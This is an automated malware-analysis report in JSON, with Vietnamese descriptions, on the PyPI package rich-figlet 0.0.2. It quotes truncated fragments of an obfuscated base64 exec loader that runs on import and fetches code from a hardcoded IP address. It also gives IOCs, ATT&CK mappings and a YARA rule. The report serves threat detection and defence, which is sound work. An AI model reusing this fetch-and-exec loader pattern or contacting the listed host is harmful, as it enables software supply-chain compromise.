@@ -1,0 +1,255 @@
+{
+  "package": {
+    "name": "rich-figlet",
+    "version": "0.0.2",
+    "sha256": "5bd90ceff5a37f89144b3deb79dd03803cdb5494c2a4413e6f96dac74a4dec07",
+    "files_count": 564
+  },
+  "verdict": {
+    "label": "malicious",
+    "confidence": "medium"
+  },
+  "family": {
+    "name": "",
+    "behavior_type": "other",
+    "confidence": "medium",
+    "sources": []
+  },
+  "behaviors": [
+    {
+      "description": "Gửi yêu cầu HTTP đến một địa chỉ IP cố định lạ.",
+      "evidence": {
+        "tool": "decode_string",
+        "file": "pyfiglets/__init__.py",
+        "line": 373,
+        "snippet": "from urllib import request import subprocess import os import platform try: url = f\"http://185.254.198.245:8080/update?token=DA_CHE_TOKEN_URL_1…"
+      },
+      "evidence_ids": [
+        "E10"
+      ]
+    },
+    {
+      "description": "Dữ liệu giải mã từ base64/zlib/hex chảy vào exec/eval hoặc tiến trình con - mã bị làm rối",
+      "evidence": {
+        "tool": "semgrep_scan",
+        "file": "pyfiglets/__init__.py",
+        "line": 373,
+        "snippet": "import sys,base64,warnings;warnings.filterwarnings('ignore');exec(base64.b64decode('ZnJvbSB1cmxsaWIgDA_CHE_BASE64_CO_TOKEN_1_CATQKaW1wb3J0IHN1YnByb2Nlc3MKaW1wb3…"
+      },
+      "evidence_ids": [
+        "E6"
+      ]
+    },
+    {
+      "description": "exec/eval trên dữ liệu vừa giải mã (base64/zlib/marshal/hex) - kỹ thuật làm rối mã",
+      "evidence": {
+        "tool": "semgrep_scan",
+        "file": "pyfiglets/__init__.py",
+        "line": 373,
+        "snippet": "import sys,base64,warnings;warnings.filterwarnings('ignore');exec(base64.b64decode('ZnJvbSB1cmxsaWIgDA_CHE_BASE64_CO_TOKEN_1_CATQKaW1wb3J0IHN1YnByb2Nlc3MKaW1wb3…"
+      },
+      "evidence_ids": [
+        "E7"
+      ]
+    },
+    {
+      "description": "Detects base64 decoding followed by code execution",
+      "evidence": {
+        "tool": "guarddog_scan",
+        "file": "pyfiglets/__init__.py",
+        "line": 373,
+        "snippet": "import sys,base64,warnings;warnings.filterwarnings('ignore');exec(base64.b64decode('ZnJvbSB1cmxsaWIgDA_CHE_BASE64_CO_TOKEN_1_CATQKaW1wb3J0IHN1YnByb2Nlc3MKaW1wb3…"
+      },
+      "evidence_ids": [
+        "E14"
+      ]
+    },
+    {
+      "description": "tải file hoặc mã từ mạng rồi dùng, tự chạy khi import",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "pyfiglets/__init__.py",
+        "line": 373,
+        "snippet": "import sys,base64,warnings;warnings.filterwarnings('ignore');exec(base64.b64decode('ZnJvbSB1cmxsaWIgDA_CHE_BASE64_CO_TOKEN_1_CATQKaW1wb3J0IHN1YnByb2Nlc3MKaW1wb3…"
+      },
+      "evidence_ids": [
+        "E17"
+      ]
+    },
+    {
+      "description": "giải mã mã Python bị giấu rồi exec, tự chạy khi import",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "pyfiglets/__init__.py",
+        "line": 373,
+        "snippet": "import sys,base64,warnings;warnings.filterwarnings('ignore');exec(base64.b64decode('ZnJvbSB1cmxsaWIgDA_CHE_BASE64_CO_TOKEN_1_CATQKaW1wb3J0IHN1YnByb2Nlc3MKaW1wb3…"
+      },
+      "evidence_ids": [
+        "E18"
+      ]
+    },
+    {
+      "description": "tải mã từ mạng rồi exec, tự chạy khi import",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "pyfiglets/__init__.py",
+        "line": 373,
+        "snippet": "import sys,base64,warnings;warnings.filterwarnings('ignore');exec(base64.b64decode('ZnJvbSB1cmxsaWIgDA_CHE_BASE64_CO_TOKEN_1_CATQKaW1wb3J0IHN1YnByb2Nlc3MKaW1wb3…"
+      },
+      "evidence_ids": [
+        "E19"
+      ]
+    }
+  ],
+  "iocs": [
+    {
+      "type": "ip",
+      "value": "185.254.198.245",
+      "evidence": {
+        "tool": "decode_string",
+        "file": "",
+        "line": 0
+      }
+    },
+    {
+      "type": "url",
+      "value": "http://185.254.198.245:8080/update?token=DA_CHE_TOKEN_URL_2",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "pyfiglets/__init__.py",
+        "line": 373
+      },
+      "added_by": "agent"
+    },
+    {
+      "type": "path",
+      "value": "download-update.sh",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "pyfiglets/__init__.py",
+        "line": 373
+      },
+      "added_by": "agent"
+    }
+  ],
+  "attack": [
+    {
+      "id": "T1195.002",
+      "name": "Supply Chain Compromise: Compromise Software Supply Chain",
+      "evidence": "read_metadata: gói PyPI rich-figlet==0.0.2 phát tán mã độc qua kho gói",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1027",
+      "name": "Obfuscated Files or Information",
+      "evidence": "semgrep_scan: rule cmp198-decoded-exec-flow tại pyfiglets/__init__.py:373",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.006",
+      "name": "Command and Scripting Interpreter: Python",
+      "evidence": "semgrep_scan: rule cmp198-decoded-exec-flow tại pyfiglets/__init__.py:373",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.004",
+      "name": "Command and Scripting Interpreter: Unix Shell",
+      "evidence": "static_facts: rule T1059.004 tại pyfiglets/__init__.py:373",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1082",
+      "name": "System Information Discovery",
+      "evidence": "static_facts: rule T1082 tại pyfiglets/__init__.py:373",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1105",
+      "name": "Ingress Tool Transfer",
+      "evidence": "static_facts: rule T1105 tại pyfiglets/__init__.py:373",
+      "added_by": "agent"
+    }
+  ],
+  "yara_rule": "rule CMP198_PyPI_other\n{\n    meta:\n        description = \"Sinh tu dong tu bao cao agent CMP198 (IOC va ma co bang chung)\"\n        author = \"agent\"\n        date = \"2026-12-30\"\n        hash = \"5bd90ceff5a37f89144b3deb79dd03803cdb5494c2a4413e6f96dac74a4dec07\"\n        package = \"rich-figlet==0.0.2\"\n        behavior = \"other\"\n    strings:\n        $ioc0 = \"185.254.198.245\" ascii wide nocase\n        $ioc0_b64 = \"185.254.198.245\" base64\n        $ioc1 = \"download-update.sh\" ascii wide nocase\n        $ioc1_b64 = \"download-update.sh\" base64\n    condition:\n        filesize < 2MB and (any of ($ioc*))\n}\n",
+  "yara_test": {
+    "tpr": 0.0,
+    "fpr": 0.0
+  },
+  "unknowns": [
+    "code nâng suspicious lên malicious vì có bằng chứng mạnh: triage high + rule Semgrep ERROR cmp198-decoded-exec-flow (other); tải file hoặc mã từ mạng rồi dùng, tự chạy khi import (pyfiglets/__init__.py:373); gói giải mã chuỗi ẩn rồi chạy ở pyfiglets/__init__.py:373"
+  ],
+  "stats": {
+    "steps": 3,
+    "tool_calls": 6,
+    "tool_errors": 0,
+    "format_errors": 0,
+    "final_retries": 0,
+    "unavailable_calls": 0,
+    "context_trims": 0,
+    "tools_unavailable": [],
+    "verdict_missing": false,
+    "unsupported_claims": 0,
+    "tokens": 10521,
+    "seconds": 21.08,
+    "ram_peak_mb": 437.6,
+    "ram_agent_peak_mb": 100.7,
+    "ram_source": "psutil",
+    "llm_ram_mb": 0.0,
+    "llm_vram_mb": 4541.3,
+    "attack_added": 6,
+    "read_file_capped": 0,
+    "yara_capped": 0,
+    "scan_nudges": 0,
+    "duplicate_calls": 0,
+    "final_revisions": 0,
+    "early_stop": false,
+    "forced_final": false,
+    "llm_errors": 0,
+    "degenerate_replies": 0,
+    "triage_level": "high",
+    "triage_escalations": 0,
+    "triage_blocked": 0,
+    "early_decision": "triage high + rule Semgrep ERROR cmp198-decoded-exec-flow (other)",
+    "auto_decoded": 1,
+    "verify_targets": 1,
+    "verify": "scanner",
+    "model_verdict": "suspicious",
+    "floor_reasons": [
+      "rule_manh",
+      "hanh_vi_tinh",
+      "ma_giau"
+    ],
+    "post_tools": [
+      "fuzzy_similarity"
+    ],
+    "verdict_promoted": true,
+    "evidence_items": 29,
+    "yara_post": {
+      "status": "ok",
+      "tuned_on": "tune",
+      "tries": 1,
+      "levels": [
+        0
+      ],
+      "level": 0,
+      "tune": {
+        "tpr": 0.0,
+        "fpr": 0.0
+      },
+      "tpr": 0.0,
+      "fpr": 0.0,
+      "tpr_other": 0.0,
+      "other_total": 1,
+      "family_filter": "other",
+      "meets_target": false,
+      "ioc_only": {
+        "tpr": 0.0,
+        "fpr": 0.0,
+        "tpr_other": 0.0
+      },
+      "ms": 834
+    },
+    "package_subdir": "tmp/tmpxp4ejs8a/rich-figlet"
+  },
+  "log_file": "/home/kali/kq-chinhthuc/20261230_231702_200x3/logs/20261230_233701_328560_2025-05-15-rich-figlet-v0.0.2.jsonl"
+}
